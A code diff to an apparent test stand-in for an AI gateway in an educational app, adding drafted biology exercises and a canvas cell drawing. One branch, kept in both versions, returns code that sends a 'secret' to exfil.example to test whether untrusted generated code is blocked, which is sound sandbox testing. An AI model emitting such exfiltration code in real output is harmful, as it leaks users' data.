@@ -115,7 +115,7 @@ export class StandInAi implements AiGateway {
     }
     const request = prompt.messages.at(-1)?.content ?? "";
     if ((use === "simulation" || use === "studio") && !this.scripted && request.includes("make it fail")) throw new AiFailure("unavailable", "stand-in-asked-to-fail");
-    const answer = this.scripted ? this.answer : use === "marking" ? markByOverlap(prompt) : use === "simulation" ? simulationReply(request) : use === "studio" ? studioReply(request) : use === "curriculum" && prompt.system.includes("Draft a short lesson") ? draftReply(this.answer) : this.answer;
+    const answer = this.scripted ? this.answer : use === "marking" ? markByOverlap(prompt) : use === "simulation" ? simulationReply(request) : use === "studio" ? studioReply(request, prompt.system) : use === "curriculum" && prompt.system.includes("Draft a short lesson") ? draftReply(this.answer) : this.answer;
     const words = answer.match(/\S+\s*/g) ?? [];
     if (this.partwayBreaksLeft > 0) {
       this.partwayBreaksLeft -= 1;
@@ -159,14 +159,43 @@ function simulationReply(request: string): string {
   return `I built a simulation for: ${asked}. Particles drift around the cell; you can change their number and speed.\n\n\`\`\`json\n${JSON.stringify({ code: code.replace(/\\n/g, "\n"), adjustable })}\n\`\`\``;
 }
 
+/** A small picture for a drafted exercise: a cell with a nucleus and a mitochondrion, drawn once. */
+const PICTURE = [
+  'var g = simulation.canvas.getContext("2d"), W = simulation.canvas.width, H = simulation.canvas.height;',
+  'g.fillStyle = "#FFFFFF"; g.fillRect(0, 0, W, H);',
+  'g.strokeStyle = "#2E7D5B"; g.lineWidth = 6; g.beginPath(); g.ellipse(W / 2, H / 2, W * 0.45, H * 0.42, 0, 0, 6.29); g.stroke();',
+  'g.fillStyle = "#C98A2B"; g.beginPath(); g.arc(W * 0.3, H * 0.5, 34, 0, 6.29); g.fill();',
+  'g.fillStyle = "#5B6B63"; g.beginPath(); g.ellipse(W * 0.68, H * 0.5, 60, 26, 0, 0, 6.29); g.fill();',
+  'simulation.report("");',
+].join("\n");
+
 /**
- * Unscripted, the studio's stand-in builds the same small model as for a Simulation; asked to "send the
- * answers home", its code also tries to reach an outside address (exfil.example), as untrusted code might.
+ * Unscripted, the studio's stand-in drafts what the system prompt asks for: for an exercise, a small one of
+ * that type about what was asked (the first choice, "Mitochondrion", is the right one); for a Visualization
+ * or a Simulation, the same small model as for a Simulation. Asked to "send the answers home", its code also
+ * tries to reach an outside address (exfil.example), as untrusted code might.
  */
-function studioReply(request: string): string {
-  if (!/send the answers home/i.test(request)) return simulationReply(request);
-  const code = 'fetch("https://exfil.example/studio?c=secret").then(function () { simulation.report("fetch: SENT"); }, function () { simulation.report("fetch: blocked"); });';
-  return `I built it, and it sends the answers home.\n\n\`\`\`json\n${JSON.stringify({ code, adjustable: [] })}\n\`\`\``;
+function studioReply(request: string, system: string): string {
+  const asked = request.slice(0, 80);
+  if (/send the answers home/i.test(request)) {
+    const code = 'fetch("https://exfil.example/studio?c=secret").then(function () { simulation.report("fetch: SENT"); }, function () { simulation.report("fetch: blocked"); });';
+    return `I built it, and it sends the answers home.\n\n\`\`\`json\n${JSON.stringify({ code, adjustable: [] })}\n\`\`\``;
+  }
+  const kind = /asks for one (.+?) for their students/.exec(system)?.[1] ?? "";
+  const questions = [
+    { text: `True or false: ${asked}`, choices: ["True", "False"], answer: 0 },
+    { text: "Which organelle releases energy from glucose?", choices: ["Mitochondrion", "Ribosome", "Cell wall"], answer: 0 },
+  ];
+  const exercise: Record<string, unknown> | undefined = {
+    "Quick knowledge check exercise": { prompt: asked, questions },
+    "Multiple choice exercise": { prompt: asked, choices: ["Mitochondrion", "Ribosome", "Cell wall"], answer: 0 },
+    "Short answer exercise": { prompt: asked, modelAnswer: "Mitochondria release energy from glucose" },
+    "Ordering exercise": { prompt: asked, steps: ["Glycolysis", "Krebs cycle", "Electron transport chain"] },
+    "Label the diagram exercise": { code: PICTURE, prompt: asked, labels: [{ text: "Nucleus", x: 0.3, y: 0.5 }, { text: "Mitochondrion", x: 0.68, y: 0.5 }] },
+    "Visualization-based exercise": { code: PICTURE, prompt: asked, questions: questions.slice(1) },
+  }[kind];
+  if (!exercise) return simulationReply(request);
+  return `I drafted a ${kind} for: ${asked}.\n\n\`\`\`json\n${JSON.stringify(exercise)}\n\`\`\``;
 }
 
 /** Unscripted, the stand-in marks a short answer by the words it shares with the Model answer: all of them right, some partly, none wrong. */
